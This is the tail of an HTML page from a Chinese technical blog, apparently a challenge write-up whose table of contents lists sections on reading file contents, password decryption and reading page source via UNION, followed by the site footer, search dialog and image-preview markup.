href="#%E8%AF%BB%E5%8F%96%E6%96%87%E4%BB%B6%E5%86%85%E5%AE%B9"><span class="toc-text">读取文件内容</span></a></li></ol></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AF%86%E7%A0%81%E8%A7%A3%E5%AF%86"><span class="toc-text">密码解密</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E5%AE%8C%E6%88%90%E6%8C%91%E6%88%98"><span class="toc-text">完成挑战</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E9%99%84%EF%BC%9A%E9%80%9A%E8%BF%87-UNION-%E8%AF%BB%E5%8F%96-index-%E9%A1%B5%E9%9D%A2%E6%BA%90%E7%A0%81"><span class="toc-text">附：通过 UNION 读取 index 页面源码</span></a></li><li class="toc-item toc-level-2"><a class="toc-link" href="#%E7%AD%94%E6%A1%88%E4%B8%8B%E8%BD%BD"><span class="toc-text">答案下载</span></a></li></ol></div>
+    </aside>
+  
+</div>
+</main>
+    </div>
+  </div>
+  <footer class="statusbar"><span>眈眈探求</span><span>UTF-8 · Markdown · <a target="_blank" rel="noopener" href="https://github.com/lyy289065406/exp-blog">GitHub</a></span></footer>
+  
+    <section id="wechat-card" popover="auto" aria-labelledby="wechat-card-title">
+      <div class="wechat-card-heading"><h2 id="wechat-card-title">关注微信公众号</h2><button id="wechat-close" type="button" aria-label="关闭微信二维码" popovertarget="wechat-card" popovertargetaction="hide">×</button></div>
+      <img src="/images/logo/exp-blog-wechat.jpg" alt="微信公众号二维码" loading="lazy">
+      <p>微信扫一扫，关注公众号</p>
+    </section>
+  
+  <dialog id="search" aria-labelledby="search-title" data-index="/workspace-search.json">
+    <form method="dialog"><h2 id="search-title">搜索文章</h2><button>关闭</button></form>
+    <input id="query" type="search" aria-label="搜索关键词" placeholder="文章标题、分类、标签">
+    <p id="search-status" role="status"></p>
+    <div id="results"></div>
+  </dialog>
+  <dialog id="image-preview" aria-label="大图预览">
+    <form method="dialog" class="image-preview-controls">
+      <a id="image-preview-original" target="_blank" rel="noopener">打开原图</a>
+      <button autofocus>关闭</button>
+    </form>
+    <img id="image-preview-content" alt="">
+  </dialog>
+  <script src="/workspace.js?v=02aedc4e75b3" defer></script>
+  
+</body>
+</html>
